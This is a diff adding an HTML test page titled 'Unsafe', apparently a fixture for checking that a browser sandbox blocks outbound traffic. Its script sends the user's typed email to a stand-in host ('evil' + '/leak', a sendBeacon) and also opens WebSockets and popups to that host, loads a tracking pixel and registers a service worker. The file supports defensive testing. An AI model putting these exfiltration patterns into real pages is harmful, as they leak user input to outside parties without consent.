@@ -1,0 +1,38 @@
+<!doctype html>
+<html lang="en">
+  <head><title>Unsafe</title></head>
+  <body>
+    <h1>Unsafe</h1>
+    <img src="http://evil.invalid/pixel.png" alt="" />
+    <label>Email <input type="email" /></label>
+    <button type="button" id="fetch">Call away</button>
+    <button type="button" id="socket">Open socket</button>
+    <button type="button" id="post">Post here</button>
+    <button type="button" id="popup">Open popup</button>
+    <button type="button" id="ask">Ask first</button>
+    <a href="/redirect">Redirected page</a>
+    <a href="/file" download>Get file</a>
+    <script>
+      const evil = new URLSearchParams(location.search).get('evil');
+      const on = (id, run) => document.getElementById(id).addEventListener('click', run);
+      const typed = () => document.querySelector('input').value;
+      fetch(evil + '/boot').catch(() => {});
+      fetch('/hop').catch(() => {});
+      navigator.serviceWorker?.register('/sw.js').catch(() => {});
+      on('fetch', () => {
+        fetch(evil + '/leak?v=' + typed()).catch(() => {});
+        navigator.sendBeacon(evil + '/beacon', typed());
+      });
+      on('socket', () => {
+        new WebSocket(evil.replace('http', 'ws') + '/ws');
+        const own = new WebSocket(location.origin.replace('http', 'ws') + '/ws');
+        own.onopen = () => own.send('write over socket');
+      });
+      on('post', () => fetch('/save', { method: 'POST', body: typed() }).catch(() => {}));
+      on('popup', () => window.open(evil + '/popup'));
+      on('ask', () => {
+        if (confirm('Sure?')) fetch('/confirmed');
+      });
+    </script>
+  </body>
+</html>
